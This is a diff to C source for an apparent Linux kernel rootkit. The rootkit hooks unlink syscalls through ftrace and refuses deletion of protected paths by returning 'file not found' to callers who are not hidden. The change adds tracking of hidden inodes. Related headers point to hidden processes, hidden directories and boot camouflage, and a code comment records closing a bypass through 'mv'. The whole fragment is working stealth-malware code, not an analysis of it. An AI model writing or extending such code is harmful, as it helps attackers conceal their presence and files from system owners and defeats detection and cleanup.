@@ -4,6 +4,7 @@
 #include "../ftrace/hook_helper.h"
 #include "../include/nch_str.h"
 #include "../include/hiding_stat.h"
+#include "../include/hidden_inodes.h"
 #include "../include/hidden_pids.h"
 #include "../include/hiding_directory_def.h"
 #include "../include/boot_camouflage.h"
@@ -1093,7 +1094,13 @@ static notrace asmlinkage long hooked_sys_unlinkat(const struct pt_regs *regs)
 
     if (!nch_caller_hidden() && unlink_path_is_protected_at(dfd, upath))
         return -ENOENT;
-    return real_sys_unlinkat(regs);
+    {
+        struct super_block *sb = nch_sb_of_path(dfd, upath);
+        long r = real_sys_unlinkat(regs);
+        if (r == 0 && sb)
+            nch_hidden_ino_del_sb(sb);
+        return r;
+    }
 }
 
 static notrace asmlinkage long hooked_sys_unlink(const struct pt_regs *regs)
@@ -1102,7 +1109,13 @@ static notrace asmlinkage long hooked_sys_unlink(const struct pt_regs *regs)
 
     if (!nch_caller_hidden() && unlink_path_is_protected(upath))
         return -ENOENT;
-    return real_sys_unlink(regs);
+    {
+        struct super_block *sb = nch_sb_of_path(AT_FDCWD, upath);
+        long r = real_sys_unlink(regs);
+        if (r == 0 && sb)
+            nch_hidden_ino_del_sb(sb);
+        return r;
+    }
 }
 
 /* v6.3x (critic): unlink alone was bypassed by `mv`, since rename is a
@@ -1177,7 +1190,13 @@ static notrace asmlinkage long hooked_sys_unlinkat32(const struct pt_regs *regs)
 
     if (!nch_caller_hidden() && unlink_path_is_protected_at(dfd, upath))
         return -ENOENT;
-    return real_sys_unlinkat32(regs);
+    {
+        struct super_block *sb = nch_sb_of_path(dfd, upath);
+        long r = real_sys_unlinkat32(regs);
+        if (r == 0 && sb)
+            nch_hidden_ino_del_sb(sb);
+        return r;
+    }
 }
 
 static notrace asmlinkage long hooked_sys_unlink32(const struct pt_regs *regs)
